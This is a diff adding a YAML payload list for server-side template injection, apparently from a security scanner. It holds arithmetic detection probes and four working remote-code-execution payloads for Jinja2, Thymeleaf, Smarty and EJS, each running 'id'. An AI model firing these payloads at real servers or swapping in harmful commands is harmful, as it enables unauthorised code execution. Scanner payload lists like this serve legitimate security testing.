@@ -1,0 +1,80 @@
+surface: ssti
+version: 1
+entries:
+  - id: ssti-jinja-arithmetic
+    payload: "{{7331*7}}"
+    context: template
+    tags: [jinja2, arithmetic]
+    risk: read
+    expected: "51317"
+  - id: ssti-twig-string-multiply
+    payload: "{{7*'7'}}"
+    context: template
+    tags: [twig, arithmetic]
+    risk: read
+    expected: "7777777"
+  - id: ssti-thymeleaf-star
+    payload: "*{7331*7}"
+    context: template
+    tags: [thymeleaf, arithmetic]
+    risk: read
+    expected: "51317"
+  - id: ssti-thymeleaf-inline
+    payload: "[[${7331*7}]]"
+    context: template
+    tags: [thymeleaf, arithmetic]
+    risk: read
+    expected: "51317"
+  - id: ssti-thymeleaf-fragment
+    payload: "__${7331*7}__::.x"
+    context: template
+    tags: [thymeleaf, spring, arithmetic]
+    risk: read
+    expected: "51317"
+  - id: ssti-velocity-set
+    payload: "#set($x=7331*7)$x"
+    context: template
+    tags: [velocity, arithmetic]
+    risk: read
+    expected: "51317"
+  - id: ssti-razor-ellipsis
+    payload: "@(7331*7)"
+    context: template
+    tags: [razor, arithmetic]
+    risk: read
+    expected: "51317"
+  - id: ssti-jsp-el
+    payload: "${7331*7}"
+    context: template
+    tags: [jsp, el, arithmetic]
+    risk: read
+    expected: "51317"
+  - id: ssti-ejs-erb
+    payload: "<%= 7331*7 %>"
+    context: template
+    tags: [ejs, erb, arithmetic]
+    risk: read
+    expected: "51317"
+  - id: ssti-jinja-rce-marker
+    payload: "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}"
+    context: template
+    tags: [jinja2, rce, aggressive]
+    risk: destructive
+    expected: "uid="
+  - id: ssti-thymeleaf-rce-marker
+    payload: "__${T(java.lang.Runtime).getRuntime().exec('id')}__::.x"
+    context: template
+    tags: [thymeleaf, spring, rce, aggressive]
+    risk: destructive
+  - id: ssti-smarty-rce-marker
+    payload: "{system('id')}"
+    context: template
+    tags: [smarty, rce, aggressive]
+    risk: destructive
+    expected: "uid="
+  - id: ssti-ejs-rce-marker
+    payload: "<%= global.process.mainModule.require('child_process').execSync('id') %>"
+    context: template
+    tags: [ejs, rce, aggressive]
+    risk: destructive
+    expected: "uid="
